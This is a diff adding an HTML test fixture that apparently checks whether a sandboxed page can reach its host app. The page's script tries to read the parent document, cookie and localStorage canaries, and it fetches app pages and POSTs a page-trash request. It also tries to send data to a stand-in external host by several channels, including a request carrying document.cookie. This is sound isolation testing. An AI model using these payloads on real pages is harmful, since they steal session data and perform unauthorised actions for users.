@@ -1,0 +1,59 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<title>敵対的HTML（読み取りと送信）</title>
+<style>
+@import url(http://external.invalid/import.css);
+@font-face { font-family: x; src: url(http://external.invalid/font.woff2); }
+body { font-family: x, sans-serif; background: url(http://external.invalid/bg.png); }
+</style>
+</head>
+<body>
+<p>敵対的HTML</p>
+<img src="http://external.invalid/static-img.png">
+<script src="http://external.invalid/static.js"></script>
+<script>
+var EXT = "http://external.invalid";
+var R = window.__results = { ran: true };
+// R[name] is true only when the attack worked.
+function attack(name, fn) {
+  try {
+    var v = fn();
+    if (v && typeof v.then === "function") {
+      v.then(function (x) { R[name] = x === true; }, function () { R[name] = false; });
+    } else {
+      R[name] = v === true;
+    }
+  } catch (e) { R[name] = false; }
+}
+// ---- reading the app
+attack("parent.document", function () { return !!parent.document.body; });
+attack("document.cookie", function () { return document.cookie.indexOf("omoikane_canary=cookie-secret") >= 0; });
+attack("localStorage", function () { return localStorage.getItem("omoikane_canary") === "storage-secret"; });
+function get(path, marker) {
+  return fetch(path).then(function (r) { return r.text(); }).then(function (t) { return t.indexOf(marker) >= 0; });
+}
+attack("fetch /", function () { return get("/", "Omoikane"); });
+attack("fetch /pages/1", function () { return get("/pages/1", "CANARY_VICTIM"); });
+attack("fetch /search", function () { return fetch("/search?q=CANARY_VICTIM").then(function () { return true; }); });
+attack("POST /pages/1/trash", function () {
+  return fetch("/pages/1/trash", { method: "POST", headers: { "Content-Type": "application/x-www-form-urlencoded" }, body: "version=1" })
+    .then(function () { return true; });
+});
+// ---- sending out
+attack("img", function () { var i = new Image(); i.src = EXT + "/img"; return false; });
+attack("script", function () { var s = document.createElement("script"); s.src = EXT + "/js"; document.head.appendChild(s); return false; });
+attack("css", function () { var l = document.createElement("link"); l.rel = "stylesheet"; l.href = EXT + "/css"; document.head.appendChild(l); return false; });
+attack("fetch ext", function () { return fetch(EXT + "/fetch", { mode: "no-cors" }).then(function () { return true; }); });
+attack("xhr", function () { var x = new XMLHttpRequest(); x.open("GET", EXT + "/xhr"); x.send(); return false; });
+// sendBeacon answers true when the request is only queued, so it proves nothing: the server decides.
+attack("beacon", function () { navigator.sendBeacon(EXT + "/beacon", "x"); return false; });
+attack("websocket", function () { var w = new WebSocket("ws://external.invalid/ws"); w.onerror = function () {}; return false; });
+attack("exfil", function () {
+  var c = ""; try { c = document.cookie; } catch (e) {}
+  return fetch(EXT + "/exfil?c=" + encodeURIComponent(c), { mode: "no-cors" }).then(function () { return true; });
+});
+</script>
+</body>
+</html>
